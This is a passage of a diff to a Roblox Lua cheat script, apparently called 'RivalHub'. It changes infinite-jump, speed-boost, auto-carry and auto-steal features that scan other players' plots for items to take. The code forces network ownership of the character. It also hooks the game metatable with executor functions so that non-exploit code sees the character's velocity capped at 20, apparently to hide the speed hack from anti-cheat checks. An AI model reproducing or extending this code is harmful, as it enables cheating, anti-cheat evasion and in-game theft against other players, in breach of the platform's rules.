+            sm:SetAttribute("RivalHubOutfitModifiedMesh", true)
         end
         sm.Parent = head
         sm.MeshType = Enum.MeshType.FileMesh
@@ -1024,169 +2305,39 @@ function applyOutfitByIndex(index)
             for _, o in ipairs(objs) do pcall(function() o:Destroy() end) end
         end
     end
-    local head2 = char:FindFirstChild("Head")
-    if head2 then
-        head2.Transparency = 0
-        head2.CanCollide = true
-        head2.LocalTransparencyModifier = 0
-        local face2 = head2:FindFirstChild("face")
-        if face2 then face2.Transparency = 0 end
-    end
-    pcall(function()
-        local neck = char:FindFirstChild("Neck")
-        if neck then neck.Enabled = true end
-    end)
-    for _, partName in ipairs({"RightUpperLeg", "RightLowerLeg", "RightFoot"}) do
-        local limb = char:FindFirstChild(partName)
-        if limb then limb.Transparency = 0 end
-    end
-    local oldKorblox = char:FindFirstChild("Korblox_RightLeg")
-    if oldKorblox then oldKorblox:Destroy() end
-
-    if applyCosmetic then
-        pcall(function() applyCosmetic(char) end)
+    if cfg.headlessKorblox then
+        applyHeadlessKorblox(char)
+    else
+        if char then
+            local head2 = char:FindFirstChild("Head")
+            if head2 then
+                head2.Transparency = 0
+                head2.CanCollide = true
+                head2.LocalTransparencyModifier = 0
+                local face2 = head2:FindFirstChild("face")
+                if face2 then face2.Transparency = 0 end
+            end
+            pcall(function()
+                local neck = char:FindFirstChild("Neck")
+                if neck then neck.Enabled = true end
+            end)
+            for _, partName in ipairs({"RightUpperLeg", "RightLowerLeg", "RightFoot"}) do
+                local limb = char:FindFirstChild(partName)
+                if limb then limb.Transparency = 0 end
+            end
+            local oldKorblox = char:FindFirstChild("Korblox_RightLeg")
+            if oldKorblox then oldKorblox:Destroy() end
+        end
     end
     if outfitSelectorLabel then outfitSelectorLabel.Text = cfg.label end
-end
-
-
-if LP.Character then
-    task.defer(function()
-        local char = LP.Character
-        if char then
-            char:WaitForChild("Humanoid", 10)
-            captureOriginalAppearance(char)
-        end
-    end)
-end
-hubConnect(LP.CharacterAdded, function(char)
-    _originalAppearance = nil
-    task.wait(0.5)
-    captureOriginalAppearance(char)
-    if currentOutfitIndex > 1 then
-        task.defer(function()
-            pcall(function() applyOutfitByIndex(currentOutfitIndex) end)
-        end)
-    end
-end)
-
-do
-    local KORBLOX_ASSET = "rbxassetid://139607718"
-    local KORBLOX_LEG_PARTS = {"RightUpperLeg", "RightLowerLeg", "RightFoot"}
-    local HEAD_ATTR = "ORSHeadlessOriginal"
-    local LEG_ATTR = "ORSKorbloxOriginal"
-    local korbloxTemplate = nil
-
-    local function hide(instance, attribute)
-        if instance:GetAttribute(attribute) == nil then
-            instance:SetAttribute(attribute, instance.Transparency)
-        end
-        instance.Transparency = 1
-    end
-
-    local function restore(character, attribute)
-        for _, instance in ipairs(character:GetDescendants()) do
-            local original = instance:GetAttribute(attribute)
-            if original ~= nil then
-                instance.Transparency = original
-                instance:SetAttribute(attribute, nil)
-            end
-        end
-    end
-
-    local function isHeadAccessory(accessory)
-        local weld = accessory:FindFirstChildWhichIsA("Weld", true) or accessory:FindFirstChildWhichIsA("WeldConstraint", true)
-        if not weld then return false end
-        local part0, part1 = weld.Part0, weld.Part1
-        return (part0 ~= nil and part0.Name == "Head") or (part1 ~= nil and part1.Name == "Head")
-    end
-
-    local function setHeadless(character, on)
-        if not on then
-            restore(character, HEAD_ATTR)
-            return
-        end
-        local head = character:FindFirstChild("Head")
-        if head then
-            hide(head, HEAD_ATTR)
-            for _, child in ipairs(head:GetChildren()) do
-                if child:IsA("Decal") then hide(child, HEAD_ATTR) end
-            end
-        end
-        for _, accessory in ipairs(character:GetChildren()) do
-            if accessory:IsA("Accessory") and isHeadAccessory(accessory) then
-                for _, part in ipairs(accessory:GetDescendants()) do
-                    if part:IsA("BasePart") then hide(part, HEAD_ATTR) end
-                end
-            end
-        end
-    end
-
-    local function getKorbloxTemplate()
-        if korbloxTemplate then return korbloxTemplate end
-        local ok, objects = pcall(function() return game:GetObjects(KORBLOX_ASSET) end)
-        if ok and type(objects) == "table" and objects[1] then
-            korbloxTemplate = objects[1]
-        end
-        return korbloxTemplate
-    end
-
-    local function setKorblox(character, on)
-        local existing = character:FindFirstChild("Korblox_RightLeg")
-        if not on then
-            restore(character, LEG_ATTR)
-            if existing then existing:Destroy() end
-            return
-        end
-        local target = character:FindFirstChild("RightUpperLeg")
-        if not target then return end
-        for _, name in ipairs(KORBLOX_LEG_PARTS) do
-            local limb = character:FindFirstChild(name)
-            if limb and limb:IsA("BasePart") then hide(limb, LEG_ATTR) end
-        end
-        if existing then return end
-        local template = getKorbloxTemplate()
-        if not template then return end
-        local model = template:Clone()
-        model.Name = "Korblox_RightLeg"
-        local mesh = model:IsA("BasePart") and model or model:FindFirstChildWhichIsA("BasePart", true)
-        if not mesh then
-            model:Destroy()
-            return
-        end
-        mesh.CanCollide = false
-        mesh.Massless = true
-        mesh.Anchored = false
-        mesh.CFrame = target.CFrame
-        local weld = Instance.new("WeldConstraint")
-        weld.Part0 = target
-        weld.Part1 = mesh
-        weld.Parent = mesh
-        model.Parent = character
-    end
-
-    function applyCosmetic(character)
-        character = character or LP.Character
-        if not character then return end
-        setHeadless(character, cosmeticValue == "Headless" or cosmeticValue == "Both")
-        setKorblox(character, cosmeticValue == "Korblox" or cosmeticValue == "Both")
-    end
-
-    function setCosmetic(mode)
-        local valid = false
-        for _, name in ipairs(COSMETIC_ORDER) do
-            if name == mode then valid = true; break end
-        end
-        cosmeticValue = valid and mode or "OFF"
-        if cosmeticSelectorLabel then cosmeticSelectorLabel.Text = cosmeticValue end
-        applyCosmetic()
-        if saveAllSettings then saveAllSettings(true) end
-    end
 end
 
 speedMode = false
 antiRagdollMode = "off"
 antiDieEnabled = false
+antiBatEnabled = false
+antiFlingEnabled = false
+jumpEnabled = false
 laggerToggled = false
 laggerCarryToggled = false
 medusaCounterEnabled = false
@@ -1197,32 +2348,23 @@ autoRightEnabled = false
 autoBatEnabled = false
 dropMode = 1
 antiLagEnabled = false
-potatoGraphicsEnabled = false
-infJumpEnabled = false
-setInfJumpVisual = nil
-fovEnabled = false
-local FOV_VALUE = 120
+removeAccessoriesEnabled = false
+stretchEnabled = false
+stretchFOV = 120
 uiLocked = false
+mobileButtonsLocked = false
+mobileButtonsEnabled = true
+mobileButtonMode = "PC"
+backgroundButtonsEnabled = false
+setBackgroundButtonsVisual = nil
+setMobileButtonMode = nil
 uiScaleValue = 90
-autoStealScaleValue = 100
-function ORS_isPC()
-    local ok, res = pcall(function()
-        if game:GetService("GuiService"):IsTenFootInterface() then return false end
-        return UIS.KeyboardEnabled and UIS.MouseEnabled
-    end)
-    return ok and res == true
-end
-ORS_PC_UI_SCALE = 150
-function ORS_applyPCScale()
-    if not ORS_isPC() then return false end
-    uiScaleValue = ORS_PC_UI_SCALE
-    if mainUIScale then mainUIScale.Scale = uiScaleValue / 100 end
-    if uiScaleBox then uiScaleBox.Text = tostring(uiScaleValue) end
-    return true
-end
 espEnabled = false
-espBoxEnabled = false
 espLineEnabled = false
+
+vividGraphicsEnabled = false
+_vividEffects = {}
+setVividVisual = nil
 
 hideButtonsEnabled = false
 setHideButtonsVisual = nil
@@ -1234,294 +2376,716 @@ _bodyLockConn = nil
 _blSuppressCount = 0
 _blWasEnabled = false
 _blRestoreTimer = nil
+_blSmoothRestore = false
 
 savedProgressBarPos = nil
 savedButtonPositions = {}
-instaResetFloatingPos = nil
-instaResetFloatingButton = nil
+savedMobilePanelPos = nil
 
-skyTheme = "OFF"
+neonWeatherEnabled = false
+skyTheme = "Off"
 skySelectorLabel = nil
+_originalLighting = nil
+setNeonWeatherVisual = nil
 
-currentAnimPack = "OFF"
+currentAnimPack = "Off"
 originalTryardAnims = nil
+tryardHeartbeatConn = nil
 animSelectorLabel = nil
 
 lastMoveDir = _V3zero
 
-local InfiniteJump = { enabled = false, conn = nil, lv = nil, att = nil, mode = nil, force = nil, accel = 3500 }
+local CoreGui = game:GetService("CoreGui")
 
-function InfiniteJump.release()
-    InfiniteJump.mode = nil
-    local lv = InfiniteJump.lv
-    if lv and lv.Parent and lv.Enabled then pcall(function() lv.Enabled = false end) end
-end
+local InfiniteJump = {
+    enabled = false,
+    mode = "hold",
+    jumpPower = 55,
+    minVelocity = 35,
+    fallClamp = -120,
+    jumpConn = nil,
+    heartbeatConn = nil,
+    presimConn = nil,
+}
 
-function InfiniteJump.destroy()
-    if InfiniteJump.lv then pcall(function() InfiniteJump.lv:Destroy() end) end
-    if InfiniteJump.att then pcall(function() InfiniteJump.att:Destroy() end) end
-    InfiniteJump.lv, InfiniteJump.att, InfiniteJump.force, InfiniteJump.mode = nil, nil, nil, nil
-end
-
-function InfiniteJump.constraint(root)
-    local lv, att = InfiniteJump.lv, InfiniteJump.att
-    if lv and lv.Parent and att and att.Parent == root then return lv end
-    InfiniteJump.destroy()
-    local created = pcall(function()
-        att = Instance.new("Attachment")
-        att:SetAttribute("_ORSSpeed", true)
-        att.Parent = root
-        lv = Instance.new("LinearVelocity")
-        lv:SetAttribute("_ORSSpeed", true)
-        lv.Attachment0 = att
-        lv.RelativeTo = Enum.ActuatorRelativeTo.World
-        lv.VelocityConstraintMode = Enum.VelocityConstraintMode.Line
-        lv.LineDirection = Vector3.yAxis
-        lv.ForceLimitMode = Enum.ForceLimitMode.Magnitude
-        InfiniteJump.force = math.max(root.AssemblyMass, 1) * InfiniteJump.accel
-        lv.MaxForce = InfiniteJump.force
-        lv.LineVelocity = 0
-        lv.Enabled = false
-        lv.Parent = root
-    end)
-    if not created then
-        InfiniteJump.destroy()
-        return nil
+local function applyInfJumpBoost(root)
+    if not root then return end
+    local velocity = root.AssemblyLinearVelocity
+    if velocity.Y < InfiniteJump.minVelocity then
+        root.AssemblyLinearVelocity = _V3new(velocity.X, InfiniteJump.jumpPower, velocity.Z)
     end
-    InfiniteJump.lv, InfiniteJump.att = lv, att
-    return lv
+    if velocity.Y < InfiniteJump.fallClamp then
+        root.AssemblyLinearVelocity = _V3new(velocity.X, InfiniteJump.fallClamp, velocity.Z)
+    end
+end
+
+local function onJumpRequest()
+    if not InfiniteJump.enabled then return end
+    local char = LP.Character
+    if not char then return end
+    local root = char:FindFirstChild("HumanoidRootPart")
+    if root then
+        pcall(function()
+            root.AssemblyLinearVelocity = _V3new(
+                root.AssemblyLinearVelocity.X,
+                InfiniteJump.jumpPower,
+                root.AssemblyLinearVelocity.Z
+            )
+        end)
+    end
+end
+
+local function onPreSimulation()
+    if not InfiniteJump.enabled then return end
+    if InfiniteJump.mode ~= "hold" then return end
+    local char = LP.Character
+    if not char then return end
+    local hum  = char:FindFirstChildOfClass("Humanoid")
+    local root = char:FindFirstChild("HumanoidRootPart")
+    if not hum or not root then return end
+
+    local held = UIS:IsKeyDown(Enum.KeyCode.Space)
+        or UIS:IsKeyDown(Enum.KeyCode.ButtonA)
+        or (hum.Jump == true)
+
+    if held then
+        applyInfJumpBoost(root)
+    else
+        local v = root.AssemblyLinearVelocity
+        if v.Y < InfiniteJump.fallClamp then
+            root.AssemblyLinearVelocity = _V3new(v.X, InfiniteJump.fallClamp, v.Z)
+        end
+    end
+end
+
+local function connectEvents()
+    if InfiniteJump.jumpConn then InfiniteJump.jumpConn:Disconnect() end
+    if InfiniteJump.heartbeatConn then InfiniteJump.heartbeatConn:Disconnect() end
+    if InfiniteJump.presimConn then InfiniteJump.presimConn:Disconnect() end
+    InfiniteJump.jumpConn = UIS.JumpRequest:Connect(onJumpRequest)
+    InfiniteJump.presimConn = RunService.PreSimulation:Connect(onPreSimulation)
+end
+
+function InfiniteJump.start()
+    if InfiniteJump.enabled then return end
+    InfiniteJump.enabled = true
+    connectEvents()
 end
 
 function InfiniteJump.stop()
     InfiniteJump.enabled = false
-    if InfiniteJump.conn then
-        InfiniteJump.conn:Disconnect()
-        InfiniteJump.conn = nil
-    end
-    InfiniteJump.destroy()
+    if InfiniteJump.jumpConn then InfiniteJump.jumpConn:Disconnect(); InfiniteJump.jumpConn = nil end
+    if InfiniteJump.heartbeatConn then InfiniteJump.heartbeatConn:Disconnect(); InfiniteJump.heartbeatConn = nil end
+    if InfiniteJump.presimConn then InfiniteJump.presimConn:Disconnect(); InfiniteJump.presimConn = nil end
 end
 
-function InfiniteJump.start()
-    if InfiniteJump.enabled and InfiniteJump.conn then return end
-    InfiniteJump.stop()
-    InfiniteJump.enabled = true
-    local hasSignal, signal = pcall(function() return RunService.PreSimulation end)
-    InfiniteJump.conn = hubConnect(hasSignal and signal or RunService.Heartbeat, function()
-        if not InfiniteJump.enabled then return end
-        local char = LP.Character; if not char then return end
-        local root = char:FindFirstChild("HumanoidRootPart")
-        local hum = char:FindFirstChildOfClass("Humanoid")
-        if not root or not hum then return end
-
-        local velocityY = root.AssemblyLinearVelocity.Y
-        local isJumpHeld = UIS:IsKeyDown(Enum.KeyCode.Space) or (hum.Jump == true)
-        local lv = InfiniteJump.constraint(root)
-
-        if not lv then
-            local velocity = root.AssemblyLinearVelocity
-            if isJumpHeld and velocity.Y < 35 then root.AssemblyLinearVelocity = Vector3.new(velocity.X, 55, velocity.Z) end
-            if velocity.Y < -120 then root.AssemblyLinearVelocity = Vector3.new(velocity.X, -120, velocity.Z) end
-            return
-        end
-
-        local force = math.max(root.AssemblyMass, 1) * InfiniteJump.accel
-        if InfiniteJump.force ~= force then
-            InfiniteJump.force = force
-            lv.MaxForce = force
-        end
-
-        if isJumpHeld and (velocityY < 35 or (InfiniteJump.mode == "up" and velocityY < 55)) then
-            InfiniteJump.mode = "up"
-            lv.LineVelocity = 55
-            if not lv.Enabled then lv.Enabled = true end
-        elseif velocityY < -120 or (InfiniteJump.mode == "clamp" and velocityY < -115) then
-            InfiniteJump.mode = "clamp"
-            lv.LineVelocity = -120
-            if not lv.Enabled then lv.Enabled = true end
-        else
-            InfiniteJump.release()
-        end
-    end)
+function InfiniteJump.setJumpPower(power)
+    power = tonumber(power) or 55
+    InfiniteJump.jumpPower = _clamp(power, 10, 200)
 end
+
+function InfiniteJump.setMode(mode)
+    InfiniteJump.mode = mode == "manual" and "manual" or "hold"
+end
+
+function InfiniteJump.isRunning() return InfiniteJump.enabled == true end
+
+InfiniteJump.stop()
 
 function getActiveMoveSpeed()
-    if laggerCarryToggled then return LAGGER_CARRY_SPEED
-    elseif laggerToggled then return LAGGER_SPEED
-    elseif speedMode then return CS
-    else return NS end
+    -- Auto Carry: only boost when actually holding something (stay Normal/Direct until grab)
+    if MVPVenixCarry and MVPVenixCarry.softStealEnabled then
+        local carrying = false
+        pcall(function() carrying = MVPVenixCarry:isCarrying() == true end)
+        if carrying then
+            MVPVenixCarry.softStealLatched = true
+            return MVPVenixCarry.softStealSpeed or CS
+        else
+            MVPVenixCarry.softStealLatched = false
+        end
+    end
+    if useVenixCarryEngine and MVPVenixCarry and MVPVenixCarry:isRunning() then return MVPVenixCarry:getActiveSpeed() end
+    -- Priority: Lagger Carry > Lagger Normal > Carry (CS) > Normal (NS)
+    if laggerCarryToggled then return LAGGER_CARRY_SPEED end
+    if laggerToggled then return LAGGER_SPEED end
+    if speedMode then return CS end -- Carry left on => use Carry Speed
+    return NS -- default on execute / normal mode
 end
 
-local HIJACK = {v = Vector3.zero, ownerCheck = 0, easeUntil = 0, active = true}
-local HIJACK_FAKE_SPEED = 16
-if type(getrawmetatable) == "function" and type(setreadonly) == "function"
-   and type(newcclosure) == "function" and type(checkcaller) == "function" then
+function getSpeedModeName()
+    if MVPVenixCarry and MVPVenixCarry.softStealEnabled and MVPVenixCarry.softStealLatched then return "AUTO CARRY" end
+    if laggerToggled or laggerCarryToggled then return "LAGGER"
+    elseif speedMode then return "CARRY"
+    else return "NORMAL" end
+end
+
+local _s2VelState = {root = nil, v = _V3zero}
+local _velChecked = setmetatable({}, {__mode = "k"})
+local _hookedVelParts = {}
+local _velocityHook = _G.__MVPVelocityHook or {hooked = false, roots = setmetatable({}, {__mode = "k"})}
+_G.__MVPVelocityHook = _velocityHook
+local function _hookVelHRP(root)
+    if not root then return end
+    _s2VelState.root = root
+    _velChecked[root] = true
+    _velocityHook.roots[root] = true
+    if _velocityHook.hooked then return end
+    if type(getrawmetatable) ~= "function" or type(setreadonly) ~= "function"
+        or type(newcclosure) ~= "function" or type(checkcaller) ~= "function" then return end
     pcall(function()
-        local mt = getrawmetatable(game)
-        setreadonly(mt, false)
-        local oldIndex = mt.__index
-        local oldNewIndex = mt.__newindex
-        local function isOurRoot(t, k)
-            local key = tostring(k)
-            if key ~= "AssemblyLinearVelocity" and key ~= "Velocity" then return false end
-            if typeof(t) ~= "Instance" or not t:IsA("BasePart") then return false end
-            if t.Name ~= "HumanoidRootPart" and t.Name ~= "Torso" and t.Name ~= "UpperTorso" then return false end
-            local char = LP.Character
-            return char ~= nil and t:IsDescendantOf(char)
+        local mt = getrawmetatable(root)
+        if not mt then return end
+        local oldIndex = rawget(mt, "__index")
+        if type(oldIndex) ~= "function" and type(oldIndex) ~= "table" then return end
+        local function original(obj, key)
+            if type(oldIndex) == "function" then return oldIndex(obj, key) end
+            return oldIndex[key]
         end
-        local hookIndex = newcclosure(function(t, k)
-            if (k == "AssemblyLinearVelocity" or k == "Velocity") and HIJACK.active and not checkcaller() then
-                local good, mine = pcall(isOurRoot, t, k)
-                if good and mine then return HIJACK.v end
+        setreadonly(mt, false)
+        mt.__index = newcclosure(function(obj, key)
+            if not checkcaller() and _velocityHook.roots[obj]
+                and (key == "AssemblyLinearVelocity" or key == "Velocity") then
+                local real = original(obj, key)
+                if real and real.Magnitude > 20 then return real.Unit * 20 end
+                return real
             end
-            if type(oldIndex) == "function" then return oldIndex(t, k) end
-            if type(oldIndex) == "table" then return oldIndex[k] end
+            return original(obj, key)
         end)
-        local hookNewIndex = newcclosure(function(t, k, value)
-            if (k == "AssemblyLinearVelocity" or k == "Velocity") and HIJACK.active and not checkcaller() then
-                local good, mine = pcall(isOurRoot, t, k)
-                if good and mine then HIJACK.v = value; return end
-            end
-            if type(oldNewIndex) == "function" then return oldNewIndex(t, k, value) end
-            if type(oldNewIndex) == "table" then oldNewIndex[k] = value; return end
-        end)
-        mt.__index = hookIndex
-        mt.__newindex = hookNewIndex
         setreadonly(mt, true)
-        _G.__ORSHook = {
-            state = HIJACK, mt = mt,
-            oldIndex = oldIndex, oldNewIndex = oldNewIndex,
-            hookIndex = hookIndex, hookNewIndex = hookNewIndex,
-        }
+        _velocityHook.hooked = true
     end)
 end
+local function _setupVelChecked(character)
+    _velocityHook.roots = setmetatable({}, {__mode = "k"})
+    _velChecked = setmetatable({}, {__mode = "k"})
+    if not character then _s2VelState.root = nil; return nil end
+    local root = character:WaitForChild("HumanoidRootPart", 5)
+    if root then _s2VelState.root = root; _velChecked[root] = true; _velocityHook.roots[root] = true end
+    return root
+end
+if LP.Character then _hookVelHRP(_setupVelChecked(LP.Character)) end
 local function _isRagdollState(hum)
     if not hum then return true end
-    local st = hum:GetState()
-    return hum.PlatformStand
-        or st == Enum.HumanoidStateType.Physics
-        or st == Enum.HumanoidStateType.Ragdoll
-        or st == Enum.HumanoidStateType.FallingDown
+    local state = hum:GetState()
+    return hum.PlatformStand or state == Enum.HumanoidStateType.Physics
+        or state == Enum.HumanoidStateType.Ragdoll or state == Enum.HumanoidStateType.FallingDown
 end
-
-local _orsVelRng = Random.new()
-local _easedSpeed = nil
-
-local function _claimNetworkOwnership(hrp)
-    local now = os.clock()
-    if now - (HIJACK.ownerCheck or 0) < 1 then return end
-    HIJACK.ownerCheck = now
-    local ok, owner = pcall(hrp.GetNetworkOwner, hrp)
-    if ok and owner ~= LP then
-        pcall(hrp.SetNetworkOwner, hrp, LP)
-    end
-end
-
-HIJACK.useConstraint = true
-HIJACK.accel = 2600
-HIJACK.brake = 650
-HIJACK.lastStep = nil
-HIJACK.force = nil
-
-function HIJACK.release()
-    local lv = HIJACK.lv
-    if lv and lv.Parent and lv.Enabled then pcall(function() lv.Enabled = false end) end
-end
-
-function HIJACK.destroy()
-    if HIJACK.lv then pcall(function() HIJACK.lv:Destroy() end) end
-    if HIJACK.att then pcall(function() HIJACK.att:Destroy() end) end
-    HIJACK.lv, HIJACK.att = nil, nil
-end
-
-function HIJACK.constraint(hrp)
-    local lv, att = HIJACK.lv, HIJACK.att
-    if lv and lv.Parent and att and att.Parent == hrp then return lv end
-    HIJACK.destroy()
-    local created = pcall(function()
-        att = Instance.new("Attachment")
-        att:SetAttribute("_ORSSpeed", true)
-        att.Parent = hrp
-        lv = Instance.new("LinearVelocity")
-        lv:SetAttribute("_ORSSpeed", true)
-        lv.Attachment0 = att
-        lv.RelativeTo = Enum.ActuatorRelativeTo.World
-        lv.VelocityConstraintMode = Enum.VelocityConstraintMode.Plane
-        lv.PrimaryTangentAxis = Vector3.xAxis
-        lv.SecondaryTangentAxis = Vector3.zAxis
-        lv.ForceLimitMode = Enum.ForceLimitMode.Magnitude
-        HIJACK.force = math.max(hrp.AssemblyMass, 1) * HIJACK.accel
-        lv.MaxForce = HIJACK.force
-        lv.PlaneVelocity = Vector2.zero
-        lv.Enabled = false
-        lv.Parent = hrp
-    end)
-    if not created then
-        HIJACK.destroy()
-        return nil
-    end
-    HIJACK.lv, HIJACK.att = lv, att
-    return lv
-end
-
-local function _applyVelocitySpeed(dir, speed, hrp)
-    if not hrp or not hrp.Parent then return end
-    if autoBatEnabled then HIJACK.release(); return end
+local function _applyVelocitySpeed(direction, speed, root)
+    if not root or not root.Parent then return end
+    if autoBatEnabled or TPBatState.enabled or (_G.__RivalHubIsBatV2 and _G.__RivalHubIsBatV2()) then return end
     if type(speed) ~= "number" or speed ~= speed or speed <= 0 or speed == math.huge then return end
-
-    local now = os.clock()
-    local dt = math.clamp(now - (HIJACK.lastStep or now), 0, 0.1)
-    HIJACK.lastStep = now
-
-    local current = hrp.AssemblyLinearVelocity
-    local verticalVelocity = current.Y
-    local lv = HIJACK.useConstraint and HIJACK.constraint(hrp) or nil
-    local mass = math.max(hrp.AssemblyMass, 1)
-    local planar, force
-
-    if dir and dir.Magnitude > 0.05 then
-        _claimNetworkOwnership(hrp)
-        local base = _easedSpeed or speed
-        _easedSpeed = base + (speed - base) * (1 - math.exp(-dt * 30))
-        _orsEngineSpeed = _easedSpeed
-        local unit = dir.Unit
-        local jx = _orsVelRng:NextNumber(-0.003, 0.003)
-        local jz = _orsVelRng:NextNumber(-0.003, 0.003)
-        HIJACK.v = _V3new(unit.X * HIJACK_FAKE_SPEED + jx, verticalVelocity, unit.Z * HIJACK_FAKE_SPEED + jz)
-        planar = Vector2.new(unit.X * _easedSpeed + jx, unit.Z * _easedSpeed + jz)
-        force = mass * HIJACK.accel * (LP:GetAttribute("Stealing") == true and 6 or 1)
+    local y = root.AssemblyLinearVelocity.Y
+    if direction and direction.Magnitude > 0.05 then
+        pcall(function() root:SetNetworkOwner(LP) end)
+        local unit = direction.Unit
+        root.AssemblyLinearVelocity = _V3new(unit.X * speed, y, unit.Z * speed)
     else
-        _easedSpeed = nil
-        _orsEngineSpeed = (_orsEngineSpeed or 0) * math.exp(-dt * 9)
-        if _orsEngineSpeed < 0.3 then _orsEngineSpeed = 0 end
-        HIJACK.v = _V3new(0, verticalVelocity, 0)
-        planar = Vector2.zero
-        local planarSpeed = math.sqrt(current.X * current.X + current.Z * current.Z)
-        local gentle = os.clock() < HIJACK.easeUntil
-        if lv then
-            if planarSpeed < 4 then HIJACK.release(); return end
-            force = mass * HIJACK.brake * (gentle and 0.5 or 1)
-        else
-            local keep = math.exp(-dt * (gentle and 21 or 36))
-            planar = Vector2.new(current.X * keep, current.Z * keep)
-        end
+        root.AssemblyLinearVelocity = _V3new(0, y, 0)
     end
-
-    if lv then
-        if HIJACK.force ~= force then
-            HIJACK.force = force
-            lv.MaxForce = force
-        end
-        lv.PlaneVelocity = planar
-        if not lv.Enabled then lv.Enabled = true end
-    else
-        hrp.AssemblyLinearVelocity = _V3new(planar.X, verticalVelocity, planar.Y)
-    end
+    _G.__RivalHubLiveSpeed = {t = os.clock(), v = speed}
 end
+function getAutoPathSpeed()
+    if laggerCarryToggled or laggerToggled then return LAGGER_SPEED end
+    return NS
+end
+
+        MVPVenixCarry = {
+            normalSpeed = NS,
+            carrySpeed = CS,
+            laggerSpeed = LAGGER_SPEED,
+            laggerCarrySpeed = LAGGER_CARRY_SPEED,
+            speedToggled = false,
+            laggerMode = 0,
+            softStealEnabled = false,
+            softStealRadius = 10,
+            softStealSpeed = 30,
+            softStealLatched = false,
+            _isCarrying = false,
+            _lastCarryCheck = 0,
+            _lvBoost = nil,
+            _lvAtt = nil,
+            _blockedTime = 0,
+            _maxForce = 2200,
+            _freeForce = 500,
+            _heartbeatConn = nil,
+            _softStealScanner = nil,
+            _softStealAnimals = {},
+            _softStealScanning = false,
+            _state = nil,
+            _dropInProgress = false,
+            _batAimbotToggled = false,
+            _rayParams = nil,
+            _rayFilter = nil,
+            _rayFilterTime = 0,
+            isCarrying = function(self)
+                local now = _tick()
+                if now - (self._lastCarryCheck or 0) < 0.1 then
+                    return self._isCarrying
+                end
+                self._lastCarryCheck = now
+                local character = LP.Character
+                if not character then
+                    self._isCarrying = false
+                    return false
+                end
+                local humanoid = character:FindFirstChildOfClass("Humanoid")
+                local walkSpeed = humanoid and humanoid.WalkSpeed or 16
+                local isCarrying = walkSpeed < 25 and walkSpeed > 0
+                local ok, result = pcall(function()
+                    return LP:GetAttribute("Stealing")
+                end)
+                ok = ok and result == true
+                local isEnabled = false
+                if ok then
+                    isEnabled = true
+                end
+                local ok2, result2 = pcall(function()
+                    return character:GetAttribute("Stealing")
+                end)
+                if ok2 and result2 == true then
+                    isEnabled = true
+                end
+                if not isEnabled then
+                    for _, name in ipairs({
+                        "Carrying",
+                        "IsCarrying",
+                        "Grabbed",
+                        "Holding",
+                        "StealHold",
+                        "HasGrab",
+                    }) do
+                        local instance = character:FindFirstChild(name)
+                        if instance then
+                            if
+                                instance:IsA("BoolValue") and instance.Value
+                                or instance:IsA("ObjectValue") and instance.Value
+                                or instance:IsA("StringValue") and instance.Value ~= ""
+                            then
+                                isEnabled = true
+                                break
+                            end
+                        end
+                    end
+                end
+                self._isCarrying = isCarrying or isEnabled
+                return self._isCarrying
+            end,
+            getActiveSpeed = function(self)
+                if self._state and (self._state.autoLeftEnabled or self._state.autoRightEnabled) then
+                    return self.normalSpeed
+                end
+                if self.softStealEnabled then
+                    -- Only switch to Auto Carry speed after a real grab, not when near the target
+                    if self:isCarrying() then
+                        self.softStealLatched = true
+                        return self.softStealSpeed
+                    end
+                    self.softStealLatched = false
+                end
+                if self.laggerMode == 1 then
+                    return self.laggerSpeed
+                end
+                if self.laggerMode == 2 then
+                    return self.laggerCarrySpeed
+                end
+                if self.speedToggled then
+                    return self.carrySpeed
+                end
+                return self.normalSpeed
+            end,
+            getStatus = function(self)
+                if not (self._state and (self._state.autoLeftEnabled or self._state.autoRightEnabled)) then
+                    if self.softStealEnabled and self:isCarrying() then
+                        return "AUTO CARRY", self.softStealSpeed
+                    end
+                    if self.laggerMode == 1 then
+                        return "LAGGER", self.laggerSpeed
+                    end
+                    if self.laggerMode == 2 then
+                        return "LAGGER CARRY", self.laggerCarrySpeed
+                    end
+                    if self.speedToggled then
+                        return "CARRY", self.carrySpeed
+                    end
+                    return "NORMAL", self.normalSpeed
+                end
+                return "NORMAL", self.normalSpeed
+            end,
+        }
+        do
+            local function destroyLV()
+                if MVPVenixCarry._lvBoost and MVPVenixCarry._lvBoost.Parent then
+                    pcall(function()
+                        MVPVenixCarry._lvBoost:Destroy()
+                    end)
+                end
+                if MVPVenixCarry._lvAtt and MVPVenixCarry._lvAtt.Parent then
+                    pcall(function()
+                        MVPVenixCarry._lvAtt:Destroy()
+                    end)
+                end
+                MVPVenixCarry._lvBoost = nil
+                MVPVenixCarry._lvAtt = nil
+            end
+            local function setupLV(parent)
+                if MVPVenixCarry._lvBoost and MVPVenixCarry._lvBoost.Parent == parent then
+                    return
+                end
+                destroyLV()
+                local attachment = Instance.new("Attachment")
+                attachment.Parent = parent
+                local linearVelocity = Instance.new("LinearVelocity")
+                linearVelocity.Name = "MVPCarryBoost"
+                attachment.Name = "MVPCarryAttachment"
+                linearVelocity.Attachment0 = attachment
+                linearVelocity.VelocityConstraintMode = Enum.VelocityConstraintMode.Plane
+                linearVelocity.PrimaryTangentAxis = _V3new(1, 0, 0)
+                linearVelocity.SecondaryTangentAxis = _V3new(0, 0, 1)
+                linearVelocity.MaxForce = MVPVenixCarry._maxForce
+                linearVelocity.PlaneVelocity = Vector2.zero
+                linearVelocity.RelativeTo = Enum.ActuatorRelativeTo.World
+                linearVelocity.Parent = parent
+                MVPVenixCarry._lvAtt = attachment
+                MVPVenixCarry._lvBoost = linearVelocity
+                pcall(function()
+                    parent:SetNetworkOwner(LP)
+                end)
+            end
+            MVPVenixCarry.scanSoftStealAnimals = function(self)
+                self._softStealAnimals = {}
+                local plots = Workspace:FindFirstChild("Plots")
+                if not plots then
+                    return
+                end
+                for _, child in ipairs(plots:GetChildren()) do
+                    if child:IsA("Model") then
+                        local animalPodiums = child:FindFirstChild("AnimalPodiums")
+                        if animalPodiums then
+                            for _, child2 in ipairs(animalPodiums:GetChildren()) do
+                                if child2:IsA("Model") then
+                                    local base = child2:FindFirstChild("Base")
+                                    base = base and base:FindFirstChild("Spawn")
+                                    if base then
+                                        table.insert(self._softStealAnimals, {
+                                            plot = child.Name,
+                                            slot = child2.Name,
+                                            worldPosition = base.Position,
+                                            uid = child.Name .. "_" .. child2.Name,
+                                        })
+                                    end
+                                end
+                            end
+                        end
+                    end
+                end
+            end
+            MVPVenixCarry.startSoftStealScanner = function(callback)
+                if callback._softStealScanner then
+                    return
+                end
+                callback._softStealScanning = true
+                callback:scanSoftStealAnimals()
+                local accumulator = 0
